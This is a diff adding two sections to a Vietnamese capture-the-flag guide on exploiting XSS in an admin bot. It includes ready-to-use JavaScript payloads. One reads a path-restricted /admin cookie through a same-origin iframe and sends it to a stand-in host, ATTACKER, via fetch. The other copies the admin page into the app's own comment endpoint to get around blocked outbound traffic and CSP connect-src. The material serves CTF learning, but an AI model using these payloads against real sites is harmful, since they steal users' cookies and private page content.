@@ -9,6 +9,8 @@ Khi JavaScript của bạn đã chạy trên trình duyệt của bot, phần c�
 - [Chuẩn bị máy nhận](#chuẩn-bị-máy-nhận)
 - [Lấy cookie](#lấy-cookie)
 - [Cookie HttpOnly: đọc trang thay vì đọc cookie](#cookie-httponly-đọc-trang-thay-vì-đọc-cookie)
+- [Cookie chỉ gửi cho một đường dẫn](#cookie-chỉ-gửi-cho-một-đường-dẫn)
+- [Bot không ra được Internet](#bot-không-ra-được-internet)
 - [Gửi request thay admin](#gửi-request-thay-admin)
 - [Payload blind XSS trọn gói](#payload-blind-xss-trọn-gói)
 - [Khi CSP chặn gửi dữ liệu ra ngoài](#khi-csp-chặn-gửi-dữ-liệu-ra-ngoài)
@@ -88,6 +90,38 @@ Trang lớn quá thì chỉ gửi phần chứa flag:
 ```
 
 Không biết flag ở trang nào? Gửi trang chủ của admin về trước, đọc các liên kết trong đó, rồi gửi payload mới đọc tiếp trang cần thiết.
+
+## Cookie chỉ gửi cho một đường dẫn
+
+Cookie đặt kèm `Path=/admin` chỉ được trình duyệt đưa cho các trang dưới `/admin`. Trang bị XSS của bạn nằm ở `/search` thì `document.cookie` **không** có cookie đó (đã thử: chỉ thấy cookie thường). Cách lấy: mở `/admin` trong một iframe cùng origin, rồi đọc cookie **của iframe**:
+
+```html
+<script>
+var f = document.createElement('iframe');
+f.src = '/admin';
+f.onload = () => fetch('https://ATTACKER/?d=' + encodeURIComponent(f.contentDocument.cookie));
+document.body.appendChild(f);
+</script>
+```
+
+Kết quả thử: nhận được `flag_admin=FLAG{...}; flag=FLAG{...}`, tức cả cookie riêng của `/admin` lẫn cookie thường. Iframe cùng origin nên trang mẹ được phép đọc `contentDocument`. Cách này cần trang `/admin` cho phép nhúng vào iframe, tức không gửi `X-Frame-Options: DENY` hay CSP `frame-ancestors 'none'`.
+
+Trên mạng hay nhắc mẹo `history.pushState(0, '', '/admin')` rồi đọc `document.cookie`. Khi thử trên Chromium, mẹo này **không** cho ra cookie của `/admin`, nên đừng mất thời gian với nó.
+
+## Bot không ra được Internet
+
+Nhiều bài để bot trong mạng nội bộ, không gửi được request tới máy nhận của bạn. Khi đó hãy để bot **ghi flag vào chính ứng dụng**, ở chỗ bạn đọc được: bình luận, hồ sơ, tin nhắn gửi cho tài khoản của bạn.
+
+```html
+<script>
+fetch('/admin').then(r => r.text()).then(t =>
+  fetch('/api/binh-luan', {method: 'POST', body: t}));
+</script>
+```
+
+Kết quả thử: nội dung trang admin, có flag, hiện ra ở trang xem bình luận. Request đi tới cùng origin nên không vướng CORS, cũng không vướng CSP `connect-src 'self'`.
+
+Trước khi viết payload, tự đăng một bình luận bình thường rồi xem request trong Burp, chép đúng đường dẫn, định dạng thân (form, JSON) và token CSRF nếu có. Nên chọn chỗ chỉ bạn đọc được (hồ sơ riêng, tin nhắn cho bạn), để người chơi khác không nhặt được flag từ bình luận công khai.
 
 ## Gửi request thay admin
 
